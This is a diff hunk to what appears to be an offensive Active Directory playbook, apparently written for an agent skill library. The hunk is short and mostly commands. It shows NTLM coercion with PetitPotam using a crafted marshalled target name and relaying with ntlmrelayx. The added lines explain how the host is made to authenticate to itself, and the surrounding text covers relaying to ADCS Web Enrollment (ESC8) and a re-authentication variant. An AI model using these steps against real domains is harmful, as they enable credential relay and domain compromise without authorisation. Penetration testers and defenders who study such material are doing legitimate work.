@@ -103,9 +103,12 @@ relay the callback:
 ntlmrelayx.py -t smb://TARGET.domain.local <SMB_RECEIVER>
 /opt/tools/PetitPotam/venv/bin/python3 /opt/tools/PetitPotam/PetitPotam.py -d domain.local -u username -p password 'TARGET1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA' TARGET.DOMAIN.LOCAL
 ```
+The coerced name is the record's single label: with the domain behind it the host logs on in the ordinary way and
+refuses itself. The relayed session is printed without a name (`/`): try a share over it.
+
 Check SMB signing first (`netexec smb --gen-relay-list`); if it is required, relay to HTTP instead —
 e.g. an ADCS Web Enrollment endpoint (chains straight into `skill_ref('adcs-methodology', 'adcs-relay-forgery')`, ESC8) —
-or, on a host that predates the September 2026 re-authentication fix, relay into a session of your
+or, on a host that predates the September 2026 re-authentication fix, relay the same name into a session of your
 own (§ Re-authentication). Variants exist (some bypass SMB port
 multiplexing; stale SPNs give a Kerberos route, `references/kerberos-relay-pac.md`) — verify against
 the target's patch level before relying on it.
